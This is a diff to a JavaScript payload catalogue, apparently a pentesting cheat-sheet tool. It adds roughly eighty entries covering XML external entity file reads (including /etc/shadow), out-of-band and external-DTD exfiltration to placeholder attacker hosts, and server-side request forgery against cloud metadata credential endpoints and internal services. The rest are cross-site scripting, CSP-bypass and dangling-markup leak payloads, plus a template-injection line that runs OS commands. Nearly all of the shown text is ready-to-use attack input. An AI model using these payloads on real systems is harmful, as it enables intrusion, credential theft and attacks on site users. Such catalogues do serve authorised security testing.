@@ -741,14 +741,597 @@ const PAYLOADS = [
 {"id":516,"category":"Server-Side Template Injection (SSTI)","subcategory":"MRO subclasses (idx 1)","payload":"{{''.__class__.__mro__[1].__subclasses__()}}","description":"Same, MRO index 1 (base type)."},
 {"id":517,"category":"Server-Side Template Injection (SSTI)","subcategory":"MRO subclasses (idx 0)","payload":"{{''.__class__.__mro__[0].__subclasses__()}}","description":"Same, MRO index 0 (str)."},
 {"id":518,"category":"Server-Side Template Injection (SSTI)","subcategory":"Read /etc/passwd (idx 40)","payload":"{{''.__class__.__mro__[2].__subclasses__()[40]('/etc/passwd').read()}}","description":"Classic file read via the file() subclass (Python 2)."},
-{"id":519,"category":"Server-Side Template Injection (SSTI)","subcategory":"Globals via linecache","payload":"{{''.__class__.__mro__[2].__subclasses__()[59].__init__.__globals__['linecache'].__dict__['os'].popen('id').read()}}","description":"Reach os.popen through linecache globals for RCE (truncated form in source)."}
+{"id":519,"category":"Server-Side Template Injection (SSTI)","subcategory":"Globals via linecache","payload":"{{''.__class__.__mro__[2].__subclasses__()[59].__init__.__globals__['linecache'].__dict__['os'].popen('id').read()}}","description":"Reach os.popen through linecache globals for RCE (truncated form in source)."},
+
+/* ============================================================
+   ADDITIONAL PAYLOADS — integrated from the supplied payload file
+   IDs reassigned to avoid collisions with the original catalog.
+   ============================================================ */
+
+  {
+    "id": 520,
+    "category": "XML External Entity (XXE)",
+    "subcategory": "Classic file read - raw",
+    "payload": "\u003c?xml version=\"1.0\" encoding=\"UTF-8\"?\u003e\u003c!DOCTYPE root [\u003c!ENTITY test SYSTEM \"file:///etc/passwd\"\u003e]\u003e\u003croot\u003e\u0026test;\u003c/root\u003e",
+    "description": "In-band XXE reading a local file into the response body."
+  },
+  {
+    "id": 521,
+    "category": "XML External Entity (XXE)",
+    "subcategory": "Classic file read - URL-encoded",
+    "payload": "%3C%3Fxml%20version%3D%221.0%22%20encoding%3D%22UTF-8%22%3F%3E%3C%21DOCTYPE%20root%20%5B%3C%21ENTITY%20test%20SYSTEM%20%22file%3A%2F%2F%2Fetc%2Fpasswd%22%3E%5D%3E%3Croot%3E%26test%3B%3C%2Froot%3E",
+    "description": "URL-encoded in-band XXE payload."
+  },
+  {
+    "id": 522,
+    "category": "XML External Entity (XXE)",
+    "subcategory": "Classic - hostname",
+    "payload": "\u003c?xml version=\"1.0\"?\u003e\u003c!DOCTYPE root [\u003c!ENTITY xxe SYSTEM \"file:///etc/hostname\"\u003e]\u003e\u003croot\u003e\u0026xxe;\u003c/root\u003e",
+    "description": "Small reliable file for quick confirmation."
+  },
+  {
+    "id": 523,
+    "category": "XML External Entity (XXE)",
+    "subcategory": "Classic - shadow",
+    "payload": "\u003c?xml version=\"1.0\"?\u003e\u003c!DOCTYPE root [\u003c!ENTITY xxe SYSTEM \"file:///etc/shadow\"\u003e]\u003e\u003croot\u003e\u0026xxe;\u003c/root\u003e",
+    "description": "Read /etc/shadow (permissions permitting)."
+  },
+  {
+    "id": 524,
+    "category": "XML External Entity (XXE)",
+    "subcategory": "Classic - URL-encoded hostname",
+    "payload": "%3C%3Fxml%20version%3D%221.0%22%3F%3E%3C%21DOCTYPE%20root%20%5B%3C%21ENTITY%20xxe%20SYSTEM%20%22file%3A%2F%2F%2Fetc%2Fhostname%22%3E%5D%3E%3Croot%3E%26xxe%3B%3C%2Froot%3E",
+    "description": "URL-encoded hostname read."
+  },
+  {
+    "id": 525,
+    "category": "XML External Entity (XXE)",
+    "subcategory": "Windows - win.ini",
+    "payload": "\u003c?xml version=\"1.0\"?\u003e\u003c!DOCTYPE root [\u003c!ENTITY xxe SYSTEM \"file:///c:/windows/win.ini\"\u003e]\u003e\u003croot\u003e\u0026xxe;\u003c/root\u003e",
+    "description": "Windows confirmation target."
+  },
+  {
+    "id": 526,
+    "category": "XML External Entity (XXE)",
+    "subcategory": "Windows - encoded",
+    "payload": "%3C%3Fxml%20version%3D%221.0%22%3F%3E%3C%21DOCTYPE%20root%20%5B%3C%21ENTITY%20xxe%20SYSTEM%20%22file%3A%2F%2F%2Fc%3A%2Fwindows%2Fwin.ini%22%3E%5D%3E%3Croot%3E%26xxe%3B%3C%2Froot%3E",
+    "description": "URL-encoded Windows LFI."
+  },
+  {
+    "id": 527,
+    "category": "XML External Entity (XXE)",
+    "subcategory": "OOB - DNS/HTTP collaborator",
+    "payload": "\u003c?xml version=\"1.0\"?\u003e\u003c!DOCTYPE root [\u003c!ENTITY xxe SYSTEM \"http://YOUR-COLLABORATOR-ID.oastify.com\"\u003e]\u003e\u003croot\u003e\u0026xxe;\u003c/root\u003e",
+    "description": "Blind XXE confirmation via Collaborator DNS/HTTP hit."
+  },
+  {
+    "id": 528,
+    "category": "XML External Entity (XXE)",
+    "subcategory": "OOB - parameter entity",
+    "payload": "\u003c?xml version=\"1.0\"?\u003e\u003c!DOCTYPE root [\u003c!ENTITY % xxe SYSTEM \"http://YOUR-COLLABORATOR-ID.oastify.com\"\u003e %xxe;]\u003e\u003croot\u003e\u003c/root\u003e",
+    "description": "Parameter-entity OOB when regular entities are blocked."
+  },
+  {
+    "id": 529,
+    "category": "XML External Entity (XXE)",
+    "subcategory": "OOB - encoded parameter entity",
+    "payload": "%3C%3Fxml%20version%3D%221.0%22%3F%3E%3C%21DOCTYPE%20root%20%5B%3C%21ENTITY%20%25%20xxe%20SYSTEM%20%22http%3A%2F%2FYOUR-COLLABORATOR-ID.oastify.com%22%3E%20%25xxe%3B%5D%3E%3Croot%3E%3C%2Froot%3E",
+    "description": "URL-encoded parameter-entity OOB."
+  },
+  {
+    "id": 530,
+    "category": "XML External Entity (XXE)",
+    "subcategory": "External DTD - trigger request",
+    "payload": "\u003c?xml version=\"1.0\"?\u003e\u003c!DOCTYPE foo [\u003c!ENTITY % xxe SYSTEM \"http://YOUR-IP:8080/malicious.dtd\"\u003e %xxe; %c;]\u003e\u003cfoo\u003e\u003c/foo\u003e",
+    "description": "Request-side XML that loads an external exfiltration DTD."
+  },
+  {
+    "id": 531,
+    "category": "XML External Entity (XXE)",
+    "subcategory": "External DTD - encoded trigger",
+    "payload": "%3C%3Fxml%20version%3D%221.0%22%3F%3E%3C%21DOCTYPE%20foo%20%5B%3C%21ENTITY%20%25%20xxe%20SYSTEM%20%22http%3A%2F%2FYOUR-IP%3A8080%2Fmalicious.dtd%22%3E%20%25xxe%3B%20%25c%3B%5D%3E%3Cfoo%3E%3C%2Ffoo%3E",
+    "description": "URL-encoded external DTD trigger."
+  },
+  {
+    "id": 532,
+    "category": "XML External Entity (XXE)",
+    "subcategory": "XInclude - file read",
+    "payload": "\u003cfoo xmlns:xi=\"http://www.w3.org/2001/XInclude\"\u003e\u003cxi:include parse=\"text\" href=\"file:///etc/hostname\"/\u003e\u003c/foo\u003e",
+    "description": "Works when you can inject into a data element but cannot add a DOCTYPE."
+  },
+  {
+    "id": 533,
+    "category": "XML External Entity (XXE)",
+    "subcategory": "XInclude - SSRF",
+    "payload": "\u003cfoo xmlns:xi=\"http://www.w3.org/2001/XInclude\"\u003e\u003cxi:include parse=\"text\" href=\"http://YOUR-COLLABORATOR-ID.oastify.com\"/\u003e\u003c/foo\u003e",
+    "description": "XInclude triggering an outbound SSRF request."
+  },
+  {
+    "id": 534,
+    "category": "XML External Entity (XXE)",
+    "subcategory": "SVG upload - file read",
+    "payload": "\u003c?xml version=\"1.0\"?\u003e\u003c!DOCTYPE svg [\u003c!ENTITY xxe SYSTEM \"file:///etc/hostname\"\u003e]\u003e\u003csvg xmlns=\"http://www.w3.org/2000/svg\" width=\"128\" height=\"128\"\u003e\u003ctext x=\"0\" y=\"16\"\u003e\u0026xxe;\u003c/text\u003e\u003c/svg\u003e",
+    "description": "Malicious SVG leaks file content into the rendered image text."
+  },
+  {
+    "id": 535,
+    "category": "XML External Entity (XXE)",
+    "subcategory": "SVG upload - SSRF",
+    "payload": "\u003csvg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\" width=\"300\" height=\"200\"\u003e\u003cimage xlink:href=\"http://YOUR-COLLABORATOR-ID.oastify.com\"/\u003e\u003c/svg\u003e",
+    "description": "SVG that causes the parser to fetch a remote URL (SSRF)."
+  },
+  {
+    "id": 536,
+    "category": "XML External Entity (XXE)",
+    "subcategory": "Billion laughs / DoS",
+    "payload": "\u003c?xml version=\"1.0\"?\u003e\u003c!DOCTYPE lolz [\u003c!ENTITY lol \"lol\"\u003e\u003c!ENTITY lol2 \"\u0026lol;\u0026lol;\u0026lol;\u0026lol;\u0026lol;\u0026lol;\u0026lol;\u0026lol;\u0026lol;\u0026lol;\"\u003e\u003c!ENTITY lol3 \"\u0026lol2;\u0026lol2;\u0026lol2;\u0026lol2;\u0026lol2;\u0026lol2;\u0026lol2;\u0026lol2;\u0026lol2;\u0026lol2;\"\u003e]\u003e\u003clolz\u003e\u0026lol3;\u003c/lolz\u003e",
+    "description": "Recursive entity expansion causes memory/CPU exhaustion (DoS - lab use only)."
+  },
+  {
+    "id": 537,
+    "category": "XML External Entity (XXE)",
+    "subcategory": "XXE to SSRF - internal service",
+    "payload": "\u003c?xml version=\"1.0\"?\u003e\u003c!DOCTYPE root [\u003c!ENTITY xxe SYSTEM \"http://127.0.0.1:8080/admin\"\u003e]\u003e\u003croot\u003e\u0026xxe;\u003c/root\u003e",
+    "description": "Use XXE to force a request to an internal admin panel and reflect its response."
+  },
+  {
+    "id": 538,
+    "category": "XML External Entity (XXE)",
+    "subcategory": "php filter wrapper",
+    "payload": "\u003c?xml version=\"1.0\"?\u003e\u003c!DOCTYPE root [\u003c!ENTITY xxe SYSTEM \"php://filter/convert.base64-encode/resource=index.php\"\u003e]\u003e\u003croot\u003e\u0026xxe;\u003c/root\u003e",
+    "description": "Read PHP source as base64 (avoids XML special-character breakage)."
+  },
+  {
+    "id": 539,
+    "category": "XML External Entity (XXE)",
+    "subcategory": "Local DTD - discover",
+    "payload": "\u003c!DOCTYPE foo [\u003c!ENTITY % local_dtd SYSTEM \"file:///usr/share/yelp/dtd/docbookx.dtd\"\u003e %local_dtd;]\u003e",
+    "description": "Probe for a local DTD on disk; a non-FileNotFound response indicates it exists."
+  },
+  {
+    "id": 540,
+    "category": "Server-Side Request Forgery (SSRF)",
+    "subcategory": "AWS metadata - raw",
+    "payload": "http://169.254.169.254/latest/meta-data/",
+    "description": "AWS EC2 IMDSv1 metadata; enumerate paths like /iam/security-credentials/."
+  },
+  {
+    "id": 541,
+    "category": "Server-Side Request Forgery (SSRF)",
+    "subcategory": "AWS metadata - URL-encoded",
+    "payload": "http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F",
+    "description": "URL-encoded AWS metadata endpoint to bypass naive keyword filters."
+  },
+  {
+    "id": 542,
+    "category": "Server-Side Request Forgery (SSRF)",
+    "subcategory": "AWS metadata - IAM creds",
+    "payload": "http://169.254.169.254/latest/meta-data/iam/security-credentials/ROLE",
+    "description": "Fetch IAM role name, then retrieve temporary AccessKeyId/SecretAccessKey/Token."
+  },
+  {
+    "id": 543,
+    "category": "Server-Side Request Forgery (SSRF)",
+    "subcategory": "GCP metadata - raw",
+    "payload": "http://metadata.google.internal/computeMetadata/v1/",
+    "description": "GCP metadata endpoint; add Metadata-Flavor: Google header in most cases."
+  },
+  {
+    "id": 544,
+    "category": "Server-Side Request Forgery (SSRF)",
+    "subcategory": "Azure metadata - raw",
+    "payload": "http://169.254.169.254/metadata/instance?api-version=2020-09-01",
+    "description": "Azure Instance Metadata Service; requires Metadata: true header."
+  },
+  {
+    "id": 545,
+    "category": "Server-Side Request Forgery (SSRF)",
+    "subcategory": "Localhost - raw",
+    "payload": "http://127.0.0.1/admin",
+    "description": "Reach internal admin panels bound to loopback."
+  },
+  {
+    "id": 546,
+    "category": "Server-Side Request Forgery (SSRF)",
+    "subcategory": "Localhost - IPv6 loopback",
+    "payload": "http://[::1]:8080/admin",
+    "description": "IPv6 loopback; frequently missed by IPv4-only blocklists."
+  },
+  {
+    "id": 547,
+    "category": "Server-Side Request Forgery (SSRF)",
+    "subcategory": "127.0.0.1 - decimal",
+    "payload": "http://2130706433/admin",
+    "description": "127.0.0.1 as a decimal integer; bypasses dotted-quad string filters."
+  },
+  {
+    "id": 548,
+    "category": "Server-Side Request Forgery (SSRF)",
+    "subcategory": "127.0.0.1 - hex",
+    "payload": "http://0x7f000001/admin",
+    "description": "Hexadecimal representation of 127.0.0.1."
+  },
+  {
+    "id": 549,
+    "category": "Server-Side Request Forgery (SSRF)",
+    "subcategory": "127.0.0.1 - short form",
+    "payload": "http://127.1/admin",
+    "description": "Shortened loopback; often accepted while full form is blocked."
+  },
+  {
+    "id": 550,
+    "category": "Server-Side Request Forgery (SSRF)",
+    "subcategory": "Internal IP - 192.168",
+    "payload": "http://192.168.0.1:8080/admin",
+    "description": "Reach a typical RFC1918 internal service; sweep octets with Intruder."
+  },
+  {
+    "id": 551,
+    "category": "Server-Side Request Forgery (SSRF)",
+    "subcategory": "file scheme - raw",
+    "payload": "file:///etc/passwd",
+    "description": "Local file read where the fetcher permits file:// URLs."
+  },
+  {
+    "id": 552,
+    "category": "Server-Side Request Forgery (SSRF)",
+    "subcategory": "gopher - raw",
+    "payload": "gopher://127.0.0.1:6379/_INFO",
+    "description": "Gopher can speak raw TCP to internal Redis/other services."
+  },
+  {
+    "id": 553,
+    "category": "Server-Side Request Forgery (SSRF)",
+    "subcategory": "dict - raw",
+    "payload": "dict://127.0.0.1:11211/stat",
+    "description": "Interact with memcached/Redis via dict:// line protocol."
+  },
+  {
+    "id": 554,
+    "category": "Server-Side Request Forgery (SSRF)",
+    "subcategory": "DNS alias (nip.io)",
+    "payload": "http://127.0.0.1.nip.io/admin",
+    "description": "Wildcard DNS resolves any subdomain to the embedded IP, bypassing hostname blocklists."
+  },
+  {
+    "id": 555,
+    "category": "Server-Side Request Forgery (SSRF)",
+    "subcategory": "Whitelist bypass - credentials @",
+    "payload": "https://expected-host:fakepassword@evil-host",
+    "description": "Validator sees expected-host; the HTTP client connects to evil-host."
+  },
+  {
+    "id": 556,
+    "category": "Server-Side Request Forgery (SSRF)",
+    "subcategory": "Whitelist bypass - fragment",
+    "payload": "https://evil-host#expected-host",
+    "description": "Fragment trick: validator sees expected-host in the URL string."
+  },
+  {
+    "id": 557,
+    "category": "Server-Side Request Forgery (SSRF)",
+    "subcategory": "Blind - Referer collaborator",
+    "payload": "Referer: https://YOUR-COLLABORATOR-ID.oastify.com",
+    "description": "Inject a Collaborator URL into the Referer header; a DNS/HTTP hit confirms blind SSRF."
+  },
+  {
+    "id": 558,
+    "category": "Server-Side Request Forgery (SSRF)",
+    "subcategory": "PDF/Markdown renderer - iframe",
+    "payload": "\u003ciframe src=\"http://localhost:5000/admin\"\u003e\u003c/iframe\u003e",
+    "description": "When user HTML/Markdown is rendered to PDF server-side, iframes reach internal services."
+  },
+  {
+    "id": 559,
+    "category": "DOM-Based XSS",
+    "subcategory": "hash -\u003e innerHTML",
+    "payload": "#\u003cimg src=x onerror=alert(1)\u003e",
+    "description": "Classic source location.hash flowing into innerHTML; server never sees the payload."
+  },
+  {
+    "id": 560,
+    "category": "DOM-Based XSS",
+    "subcategory": "hash -\u003e innerHTML - URL-encoded",
+    "payload": "%23%3Cimg%20src%3Dx%20onerror%3Dalert%281%29%3E",
+    "description": "URL-encoded hash -\u003e innerHTML payload."
+  },
+  {
+    "id": 561,
+    "category": "DOM-Based XSS",
+    "subcategory": "search -\u003e innerHTML",
+    "payload": "?q=\u003csvg onload=alert(1)\u003e",
+    "description": "Query-string source flowing into innerHTML or document.write."
+  },
+  {
+    "id": 562,
+    "category": "DOM-Based XSS",
+    "subcategory": "document.write",
+    "payload": "#\u003cscript\u003ealert(1)\u003c/script\u003e",
+    "description": "document.write(location.hash) executes the injected script."
+  },
+  {
+    "id": 563,
+    "category": "DOM-Based XSS",
+    "subcategory": "eval(hash)",
+    "payload": "#alert(1)",
+    "description": "eval(location.hash.slice(1)) executes attacker-controlled JavaScript."
+  },
+  {
+    "id": 564,
+    "category": "DOM-Based XSS",
+    "subcategory": "location.href - javascript URI",
+    "payload": "#javascript:alert(1)",
+    "description": "location.href = location.hash without scheme validation allows javascript: URIs."
+  },
+  {
+    "id": 565,
+    "category": "DOM-Based XSS",
+    "subcategory": "jQuery selector",
+    "payload": "#\u003cimg src=1 onerror=alert(1)\u003e",
+    "description": "$(location.hash) treats the hash as HTML if it starts with '\u003c'; common in hashchange handlers."
+  },
+  {
+    "id": 566,
+    "category": "DOM-Based XSS",
+    "subcategory": "window.name -\u003e innerHTML",
+    "payload": "\u003cimg src=1 onerror=alert(1)\u003e",
+    "description": "Set window.name from an opener page, then the target writes it to innerHTML."
+  },
+  {
+    "id": 567,
+    "category": "DOM-Based XSS",
+    "subcategory": "postMessage -\u003e innerHTML",
+    "payload": "\u003ciframe src=\"https://TARGET/\" onload=\"this.contentWindow.postMessage('\u003cimg src=1 onerror=alert(1)\u003e','*')\"\u003e\u003c/iframe\u003e",
+    "description": "Target listens for message events and passes e.data directly to innerHTML."
+  },
+  {
+    "id": 568,
+    "category": "DOM-Based XSS",
+    "subcategory": "DOM clobbering - anchor",
+    "payload": "\u003ca id=x name=x href=\"javascript:alert(1)\"\u003e\u003c/a\u003e",
+    "description": "Clobber a variable or form element that later code assumes is safe."
+  },
+  {
+    "id": 569,
+    "category": "DOM-Based XSS",
+    "subcategory": "DOM clobbering - form",
+    "payload": "\u003cform id=x\u003e\u003cinput name=y value=\"javascript:alert(1)\"\u003e\u003c/form\u003e",
+    "description": "Clobber x.y or document.x.y; useful when a script reads a global without declaring it."
+  },
+  {
+    "id": 570,
+    "category": "DOM-Based XSS",
+    "subcategory": "eval(atob) via hash",
+    "payload": "#eval(atob('YWxlcnQoMSk='))",
+    "description": "Base64-decoded eval via hash sink to bypass keyword filters."
+  },
+  {
+    "id": 571,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "onbeforematch (hidden until-found)",
+    "payload": "\u003cinput type=hidden id=x onbeforematch=alert(1) hidden=until-found\u003e",
+    "description": "Fires when a hidden=until-found element is revealed by find-in-page."
+  },
+  {
+    "id": 572,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "onbeforeprint",
+    "payload": "\u003cbody onbeforeprint=alert(1)\u003e",
+    "description": "Fires before the page is printed."
+  },
+  {
+    "id": 573,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "onbegin (SVG animate)",
+    "payload": "\u003csvg\u003e\u003canimate onbegin=alert(1) attributeName=x dur=1s\u003e",
+    "description": "SVG animation begin event; no interaction required."
+  },
+  {
+    "id": 574,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "oncontentvisibilityautostatechange",
+    "payload": "\u003cxss oncontentvisibilityautostatechange=alert(1) style=display:block;content-visibility:auto\u003e",
+    "description": "Fires when content-visibility state changes; works on many HTML tags."
+  },
+  {
+    "id": 575,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "oncontentvisibilityautostatechange (input)",
+    "payload": "\u003cinput type=hidden oncontentvisibilityautostatechange=alert(1) style=content-visibility:auto\u003e",
+    "description": "Hidden-input variant of the content-visibility event."
+  },
+  {
+    "id": 576,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "onend (SVG animate)",
+    "payload": "\u003csvg\u003e\u003canimate onend=alert(1) attributeName=x dur=1s\u003e",
+    "description": "Fires when an SVG animation ends."
+  },
+  {
+    "id": 577,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "onfocus + autofocus (custom tag)",
+    "payload": "\u003cxss onfocus=alert(1) autofocus tabindex=1\u003e",
+    "description": "Custom tag with autofocus and tabindex; fires without user interaction."
+  },
+  {
+    "id": 578,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "onloadedmetadata (audio)",
+    "payload": "\u003caudio autoplay onloadedmetadata=alert(1)\u003e\u003csource src=validaudio.wav type=audio/wav\u003e\u003c/audio\u003e",
+    "description": "Fires when media metadata loads; some browsers require muted."
+  },
+  {
+    "id": 579,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "onloadstart (audio)",
+    "payload": "\u003caudio onloadstart=alert(1)\u003e\u003csource\u003e\u003c/audio\u003e",
+    "description": "Fires when the resource starts loading."
+  },
+  {
+    "id": 580,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "onpageshow",
+    "payload": "\u003cbody onpageshow=alert(1)\u003e",
+    "description": "Fires when the page is shown, including from bfcache."
+  },
+  {
+    "id": 581,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "onrepeat (SVG animate)",
+    "payload": "\u003csvg\u003e\u003canimate onrepeat=alert(1) attributeName=x dur=1s repeatCount=2\u003e",
+    "description": "Fires when an SVG animation repeats."
+  },
+  {
+    "id": 582,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "onsecuritypolicyviolation",
+    "payload": "\u003cxss onsecuritypolicyviolation=alert(1)\u003eXSS\u003c/xss\u003e",
+    "description": "Fires on CSP violations; site-specific but useful when CSP is present."
+  },
+  {
+    "id": 583,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "onanimationcancel",
+    "payload": "\u003cstyle\u003e@keyframes x{from{left:0;}to{left:1000px;}}:target{animation:10s ease-in-out 0s 1 x;}\u003c/style\u003e\u003cxss id=x style=\"position:absolute;\" onanimationcancel=alert(1)\u003e\u003c/xss\u003e",
+    "description": "Requires a CSS animation; fires when the animation is cancelled."
+  },
+  {
+    "id": 584,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "onanimationend",
+    "payload": "\u003cstyle\u003e@keyframes x{}\u003c/style\u003e\u003cxss style=\"animation-name:x\" onanimationend=alert(1)\u003e\u003c/xss\u003e",
+    "description": "Fires when a CSS animation ends; keyframes can be empty."
+  },
+  {
+    "id": 585,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "onanimationstart",
+    "payload": "\u003cstyle\u003e@keyframes x{}\u003c/style\u003e\u003cxss style=\"animation-name:x\" onanimationstart=alert(1)\u003e\u003c/xss\u003e",
+    "description": "Fires immediately when a CSS animation starts."
+  },
+  {
+    "id": 586,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "oncuechange (track)",
+    "payload": "\u003cvideo controls\u003e\u003csource src=validvideo.mp4 type=video/mp4\u003e\u003ctrack default oncuechange=alert(1) src=\"data:text/vtt,WEBVTT FILE 1 00:00:00.000 --\u003e 00:00:01.000 X\"\u003e\u003c/video\u003e",
+    "description": "Fires when a subtitle cue changes; requires a valid WebVTT track."
+  },
+  {
+    "id": 587,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "ontoggle (popover)",
+    "payload": "\u003cbutton popovertarget=x\u003eX\u003c/button\u003e\u003cdiv popover id=x ontoggle=alert(1)\u003e",
+    "description": "Popover API toggle event; fires when the popover opens or closes."
+  },
+  {
+    "id": 588,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "onbeforetoggle",
+    "payload": "\u003cbutton popovertarget=x\u003eX\u003c/button\u003e\u003cdiv popover id=x onbeforetoggle=alert(1)\u003e",
+    "description": "Fires before a popover toggles open/closed."
+  },
+  {
+    "id": 589,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "onwheel",
+    "payload": "\u003cxss onwheel=alert(1) style=\"display:block;height:100px;width:100px;\"\u003escroll\u003c/xss\u003e",
+    "description": "Fires on mouse wheel scroll over the element."
+  },
+  {
+    "id": 590,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "Multi-context polyglot",
+    "payload": "javascript:/*--\u003e\u003c/title\u003e\u003c/style\u003e\u003c/textarea\u003e\u003c/script\u003e\u003c/xmp\u003e\u003csvg/onload='+/\\\"/+![]+/'/*\\*/`/'/`\u003c/svg\u003e/*",
+    "description": "Covers javascript: URI, HTML injection, and SVG onload contexts."
+  },
+  {
+    "id": 591,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "data URI - base64",
+    "payload": "data:text/html;base64,PHN2Zy9vbmxvYWQ9YWxlcnQoMik+",
+    "description": "Base64-encoded \u003csvg/onload=alert(2)\u003e in a data: URI."
+  },
+  {
+    "id": 592,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "Dangling markup - img src",
+    "payload": "\u003cimg src=\"//evil?",
+    "description": "Leaks subsequent markup through the unclosed src attribute to an attacker server."
+  },
+  {
+    "id": 593,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "Dangling markup - form + textarea",
+    "payload": "\u003cform action=//evil\u003e\u003cbutton\u003eXSS\u003c/button\u003e\u003ctextarea name=x\u003e",
+    "description": "Captures markup inside the textarea and submits it to the attacker."
+  },
+  {
+    "id": 594,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "CSP bypass - base-uri missing",
+    "payload": "\u003cbase href=\"//evil/\"\u003e",
+    "description": "If CSP does not restrict base-uri, a base tag can redirect relative script loads."
+  },
+  {
+    "id": 595,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "CSP bypass - JSONP endpoint",
+    "payload": "\u003cscript src=\"https://trusted.com/jsonp?callback=alert(1)//\"\u003e\u003c/script\u003e",
+    "description": "Abuses a whitelisted JSONP endpoint to execute an attacker-controlled callback."
+  },
+  {
+    "id": 596,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "Trusted Types DOM clobbering",
+    "payload": "\u003cform id=policy\u003e\u003cinput name=createHTML value=alert(1)\u003e\u003c/form\u003e",
+    "description": "Clobbers a Trusted Types policy object so a later sink uses attacker data."
+  },
+  {
+    "id": 597,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "Dangling markup - meta refresh",
+    "payload": "\u003cmeta http-equiv=refresh content='0;url=//evil?",
+    "description": "Dangling meta refresh content attribute leaks subsequent markup."
+  },
+  {
+    "id": 598,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "SVG foreignObject",
+    "payload": "\u003csvg\u003e\u003cforeignObject\u003e\u003ciframe srcdoc=\"\u003cscript\u003ealert(1)\u003c/script\u003e\"\u003e\u003c/iframe\u003e\u003c/foreignObject\u003e\u003c/svg\u003e",
+    "description": "Allows embedding HTML/JS when script tags are filtered inside SVG."
+  },
+  {
+    "id": 599,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "MathML mtext + table",
+    "payload": "\u003cmath\u003e\u003cmtext\u003e\u003ctable\u003e\u003cmglyph\u003e\u003cstyle\u003e\u003c!--\u003c/style\u003e\u003cimg src=x onerror=alert(1)\u003e",
+    "description": "MathML/table parser confusion that bypasses some mXSS filters."
+  },
+  {
+    "id": 600,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "noscript mXSS",
+    "payload": "\u003cnoscript\u003e\u003cp title=\"\u003c/noscript\u003e\u003cimg src=x onerror=alert(1)\u003e\"\u003e",
+    "description": "mXSS via noscript parsing differences between server and browser."
+  },
+  {
+    "id": 601,
+    "category": "Cross-Site Scripting (XSS)",
+    "subcategory": "srcdoc - escaped quotes",
+    "payload": "\u003ciframe srcdoc=\"\u0026lt;script\u0026gt;alert(1)\u0026lt;/script\u0026gt;\"\u003e",
+    "description": "srcdoc with HTML-entity-encoded script content."
+  }
+,
+
 ];
 
 const CATEGORIES = [
   "Upload Insecure Files","PHP Web Shells","Web Shells (One-liners)","Polyglot Payloads",
   "Command Injection","Cross-Site Scripting (XSS)","SQL Injection","File Inclusion (LFI/RFI)",
   "Server-Side Request Forgery (SSRF)","XML External Entity (XXE)","Deserialization",
-  "Path Traversal","Exiftool Commands","Server-Side Template Injection (SSTI)"
+  "Path Traversal","Exiftool Commands","Server-Side Template Injection (SSTI)",
+  "DOM-Based XSS"
 ];
 
 // Per-category accent colors for the left bars / nav.
@@ -758,7 +1341,7 @@ const COLORS = {
   "SQL Injection":"#79c0ff","File Inclusion (LFI/RFI)":"#56d4dd",
   "Server-Side Request Forgery (SSRF)":"#f0883e","XML External Entity (XXE)":"#a5d6ff",
   "Deserialization":"#e3b341","Path Traversal":"#6cb6ff","Exiftool Commands":"#8ddb8c",
-  "Server-Side Template Injection (SSTI)":"#ff7b9c"
+  "Server-Side Template Injection (SSTI)":"#ff7b9c","DOM-Based XSS":"#d2a8ff"
 };
 function slug(s){return s.toLowerCase().replace(/[^a-z0-9]+/g,'-').replace(/^-|-$/g,'');}
 
